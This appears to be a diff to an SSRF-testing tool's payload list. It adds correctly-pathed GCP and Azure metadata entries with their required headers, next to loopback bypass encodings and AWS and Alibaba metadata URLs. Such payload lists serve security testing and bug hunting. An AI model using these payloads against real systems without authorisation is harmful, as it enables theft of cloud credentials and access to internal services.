@@ -50,28 +50,41 @@ def oob_value_forms(host: str) -> list[tuple[str, str]]:
     ]
 
 
-# (label, value) — value is the literal string to inject; %HOST% is
-# substituted with the injection target's own real hostname where a
-# payload is self-referential (the URL-parsing-discrepancy tricks).
-INTERNAL_TARGET_PAYLOADS: list[tuple[str, str]] = [
-    ("localhost", "http://localhost/"),
-    ("loopback_ip", "http://127.0.0.1/"),
-    ("unspecified_ip", "http://0.0.0.0/"),
-    ("short_loopback", "http://127.1/"),
-    ("cidr_loopback_variant", "http://127.0.1.3/"),
-    ("decimal_loopback", "http://2130706433/"),
-    ("octal_loopback", "http://0177.0.0.1/"),
-    ("hex_loopback", "http://0x7f000001/"),
-    ("ipv6_loopback", "http://[::1]/"),
-    ("ipv6_v4mapped_loopback", "http://[::ffff:127.0.0.1]/"),
-    ("ip6_localhost_hostname", "http://ip6-localhost/"),
-    ("aws_gcp_azure_metadata", "http://169.254.169.254/latest/meta-data/"),
-    ("decimal_metadata", "http://2852039166/"),
-    ("hex_metadata", "http://0xa9fea9fe/"),
-    ("alibaba_metadata", "http://100.100.100.200/latest/meta-data/"),
-    ("nip_io_metadata", "http://169.254.169.254.nip.io/latest/meta-data/"),
-    ("localtest_me", "http://localtest.me/"),
-    ("dotlocalhost_tld", "http://ssrf-recon-probe.localhost/"),
+# (label, value, extra_headers) — value is the literal string to inject;
+# extra_headers are set on OUR OWN probe request, not something we can
+# force onto the target's outbound fetch. They exist only to catch one
+# narrow, real bug class: an app that happens to forward some of the
+# client's own request headers onto its server-side fetch (a proxy/
+# passthrough bug). This does NOT bypass GCP/Azure's real requirement
+# that THEIR request carry the header, or AWS IMDSv2's two-step token
+# handshake -- neither is achievable via a single injected URL at all,
+# documented in hunt-ssrf/SKILL.md. Added 2026-12-14 after the realization
+# that the single prior "aws_gcp_azure_metadata" entry used AWS/Alibaba's
+# path shape (/latest/meta-data/) for all three providers, which is
+# simply the wrong path for GCP (/computeMetadata/v1/) and Azure
+# (/metadata/instance) -- those two now get their own, correctly-pathed
+# entries instead of silently reusing AWS's.
+INTERNAL_TARGET_PAYLOADS: list[tuple[str, str, dict[str, str]]] = [
+    ("localhost", "http://localhost/", {}),
+    ("loopback_ip", "http://127.0.0.1/", {}),
+    ("unspecified_ip", "http://0.0.0.0/", {}),
+    ("short_loopback", "http://127.1/", {}),
+    ("cidr_loopback_variant", "http://127.0.1.3/", {}),
+    ("decimal_loopback", "http://2130706433/", {}),
+    ("octal_loopback", "http://0177.0.0.1/", {}),
+    ("hex_loopback", "http://0x7f000001/", {}),
+    ("ipv6_loopback", "http://[::1]/", {}),
+    ("ipv6_v4mapped_loopback", "http://[::ffff:127.0.0.1]/", {}),
+    ("ip6_localhost_hostname", "http://ip6-localhost/", {}),
+    ("aws_imds_v1", "http://169.254.169.254/latest/meta-data/", {}),
+    ("gcp_metadata", "http://169.254.169.254/computeMetadata/v1/", {"Metadata-Flavor": "Google"}),
+    ("azure_metadata", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", {"Metadata": "true"}),
+    ("decimal_metadata", "http://2852039166/", {}),
+    ("hex_metadata", "http://0xa9fea9fe/", {}),
+    ("alibaba_metadata", "http://100.100.100.200/latest/meta-data/", {}),
+    ("nip_io_metadata", "http://169.254.169.254.nip.io/latest/meta-data/", {}),
+    ("localtest_me", "http://localtest.me/", {}),
+    ("dotlocalhost_tld", "http://ssrf-recon-probe.localhost/", {}),
 ]
 
 # The URL-parsing-discrepancy battery (Orange Tsai, Black Hat 2017) needs
